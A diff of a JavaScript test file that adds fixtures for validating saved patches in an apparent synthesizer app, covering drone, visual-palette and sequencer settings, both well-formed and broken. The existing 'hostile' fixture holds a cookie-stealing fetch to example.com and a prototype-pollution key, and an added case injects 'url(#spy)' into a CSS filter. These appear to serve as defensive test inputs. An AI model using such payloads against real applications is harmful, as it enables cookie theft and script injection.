@@ -54,6 +54,11 @@ const adsr = (n, one = { attack: 0.5, decay: 0.2, sustain: 0.5, release: 1 }) =>
 const droneVoices = (n) => Array.from({ length: n }, (_, i) => ({ type: ['triangle', 'bell'][i % 2], freq: 110 * (i + 1), volume: 0.4, detune: 3 * i, pan: 0, adsr: adsr(1)[0] }));
 // As an older save has them: no rate and no cables.
 const dials = Object.fromEntries(['timbre', 'tone', 'decay', 'hold', 'body', 'drift', 'space', 'size', 'shimmer', 'echo', 'echoTime', 'echoFeedback'].map(k => [k, 0.3]));
+const steps = (f) => Array.from({ length: 16 }, (_, k) => f(k));
+/** The sequencer's four voices; `more` is put over the last. */
+const sequence = (more = {}) => Array.from({ length: 4 }, (_, i) => ({
+  name: `Voice ${i}`, type: ['auto', 'sine', 'bell', 'square'][i], steps: steps(k => k % (i + 2) === 0), probability: steps(k => k / 15), duration: steps(k => 0.25 * (k + 1)), pitch: steps(k => 36 + 12 * i + k), volume: steps(() => 0.6), adsr: adsr(1)[0], ...(i === 3 && more),
+}));
 const given = {
   hostile: { bpm: 91, formulaX: 'fetch("https://example.com/" + document.cookie)', formulaY: 'w/', qMod: 1e9, baseFreq: 'loud', adsr: adsr(10000, {}), enabledVoices: [true], rack: { model: 'constructor' }, constructor: 1 },
   'out of range': { baseFreq: -5, glide: 1e300, scanCenterX: 7, triggerThreshold: -1, rootNoteIndex: 99, changeAmount: 0 },
@@ -65,6 +70,17 @@ const given = {
   'made from no shipped patch': { patchName: null, bpm: 81 },
   'a drone': { isDroneEnabled: true, droneVoices: droneVoices(4), droneRack: dials, droneLfoTarget: 'pan', droneLfoAmount: 1, dronePreset: 'Crystal Caves' },
   'a drone, its parts wrong': { isDroneEnabled: 1, droneVoices: [...droneVoices(3), { ...droneVoices(1)[0], adsr: {} }], droneRack: { ...dials, tone: 'dark' }, droneLfoTarget: 'nonsense', droneFilterCutoff: 1e9, droneMovementEffect: 'phaser', droneMovementParams: { rate: 3 } },
+  'a look': { visualColorMode: 'auto', visualPalette: ['#FF0080', '#00ff80'], visualPaletteName: 'Mine', visualBackgroundFilter: 'high-contrast', isVisualsEvolving: true, visualsEvolutionAmount: 7, isEvolutionLinked: false },
+  'a look, its parts wrong': { visualColorMode: 'rainbow', visualPalette: ['#ff0080', 'red'], visualPaletteName: 'x'.repeat(81), visualBackgroundFilter: 'url(#spy)', isVisualsEvolving: 1, visualsEvolutionAmount: '1', isEvolutionLinked: null, bpm: 82 },
+  'palettes of no size': { visualPalette: [], visualBackgroundFilter: 'none', visualColorMode: 'preset' },
+  'a palette too long': { visualPalette: new Array(9).fill('#ffffff'), visualPaletteName: '' },
+  'a sequence': { isDroneSequencerEnabled: true, droneSequencerBpm: 133, droneSequencerSwing: 0.3, droneSequencerVoices: sequence(), droneSequencerMasterVolumes: [0.1, 0.2, 0.3, 0.4], seqRack: { ...dials, rate: 0.7, cables: [{ from: 'steps', to: 'timbre', amount: 0.5 }] }, isSequencerGenerative: true, sequencerPreset: 'Night Drive', seqTextureEffect: 'none' },
+  'a sequence, its numbers out of range': { droneSequencerBpm: 1e9, droneSequencerSwing: -1, droneSequencerVoices: sequence({ probability: steps(() => 7), duration: steps(() => 99), pitch: steps(() => 500), volume: steps(() => -1) }) },
+  'a sequence, its parts wrong': { isDroneSequencerEnabled: 1, droneSequencerMasterVolumes: [1, 1, 1], seqRack: { ...dials, echo: true }, isSequencerGenerative: 'yes', sequencerPreset: 4, droneSequencerVoices: sequence().slice(1), droneSequencerBpm: 99 },
+  ...Object.fromEntries(Object.entries({
+    'steps as numbers': { steps: steps(() => 1) }, '15 steps': { steps: steps(() => true).slice(1) }, '17 pitches': { pitch: [...steps(() => 60), 60] }, 'a pitch in words': { pitch: steps(k => (k === 9 ? 'C4' : 60)) },
+    'no name': { name: undefined }, 'a name too long': { name: 'x'.repeat(81) }, 'an unknown wave': { type: 'organ' }, 'no envelope': { adsr: undefined }, 'one volume for all': { volume: 0.5 }, 'no chances': { probability: undefined },
+  }).map(([what, wrong]) => [`a sequence with ${what}`, { bpm: 82, droneSequencerVoices: sequence(wrong) }])),
   'a rack, part of it': { rack: { model: 'bell', bed: 'none', timbre: 0.5 }, bpm: 80 },
 };
 const cutDown = Object.fromEntries(Object.entries(given).map(([what, data]) => {
